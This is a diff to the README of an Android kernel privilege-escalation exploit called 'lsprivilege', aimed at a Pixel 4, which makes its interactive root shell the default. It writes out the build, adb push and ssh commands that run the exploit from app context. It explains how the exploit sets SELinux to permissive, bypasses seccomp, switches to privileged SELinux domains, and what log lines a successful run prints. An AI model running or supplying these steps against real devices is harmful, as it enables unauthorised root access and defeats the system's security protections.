@@ -42,17 +42,20 @@ The working exploit is the 4.14 `sigreturn_stack` variant:
 make -C src lsprivilege        # uses $ANDROID_NDK_HOME or ~/android-ndk-r29
 adb push build/native/lsprivilege /data/local/tmp/
 adb shell chmod 755 /data/local/tmp/lsprivilege
+# Interactive root shell by default (Enforcing restored on exit)
 adb shell /data/local/tmp/lsprivilege --pixel4
 
-# Interactive root shell on the current terminal (Enforcing restored on exit)
-adb shell /data/local/tmp/lsprivilege --pixel4 --shell
+# Non-interactive handoff / temporary-root behavior
+adb shell /data/local/tmp/lsprivilege --pixel4 --no-shell
 ```
 
-`--shell` generates the root handoff script in memory and passes it to
-`/system/bin/sh -c` (no `.lsprivilege_root.sh` file is created). The script runs
-`/system/bin/sh -i` over the invoking shell's stdin/stdout/stderr and restores
-SELinux Enforcing when the shell exits. The native parent stays alive until the
-shell exits (the holder thread's kernel stack owns the temporary fops table).
+The interactive root shell is the default. The root handoff script is generated
+in memory and passed to `/system/bin/sh -c` (no `.lsprivilege_root.sh` file is
+created). The script runs `/system/bin/sh -i` over the invoking shell's
+stdin/stdout/stderr and restores SELinux Enforcing when the shell exits. The
+native parent stays alive until the shell exits (the holder thread's kernel
+stack owns the temporary fops table). Pass `--no-shell` for the old detached
+handoff behavior.
 
 File logging is disabled by default: no `.lsprivilege_ksu.log` is written and
 the interactive shell detects completion by polling the SELinux enforcing flag.
@@ -112,14 +115,17 @@ Run from Termux/SSH (app domain):
 scp build/native/lsprivilege android-pwn:lsprivilege
 ssh android-pwn 'cd ~ && chmod 755 lsprivilege && ./lsprivilege --pixel4 --no-perf'
 
-# Interactive filter-free root shell from app context
-ssh -tt android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf --shell'
+# Interactive filter-free root shell from app context (default behavior)
+ssh -tt android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf'
+
+# Non-interactive handoff / temporary-root behavior
+ssh android-pwn 'cd ~ && ./lsprivilege --pixel4 --no-perf --no-shell'
 
 # Optional: switch the interactive shell to a more privileged SELinux domain
 # while permissive (e.g. shell or vendor_init; the outer handoff script keeps
 # its original context so it can restore Enforcing on exit).
-./lsprivilege --pixel4 --no-perf --shell --shell-domain u:r:shell:s0
-./lsprivilege --pixel4 --no-perf --shell --shell-domain u:r:vendor_init:s0
+./lsprivilege --pixel4 --no-perf --shell-domain u:r:shell:s0
+./lsprivilege --pixel4 --no-perf --shell-domain u:r:vendor_init:s0
 ```
 
 By default the exploit writes no files at all: the root handoff script is
@@ -128,6 +134,7 @@ Passing `--log-file` enables `$TMPDIR/.lsprivilege_ksu.log`
 (`/data/data/com.termux/files/usr/tmp/.lsprivilege_ksu.log`). A successful run
 logs `select non-perf slide=...`, `SELinux permissive`,
 `child is root with full credentials!`, `child seccomp filter bypassed`, and
-(with `--log-file`) `session: done enforce=Enforcing`. Without `--shell`, the
+(with `--log-file`) `session: done enforce=Enforcing`. With `--no-shell`, the
 handoff probe checks `/proc/modules` for the module polling window (~3 s) and
-returns; with `--shell`, exit the root shell to restore Enforcing.
+returns; in the default interactive mode, exit the root shell to restore
+Enforcing.
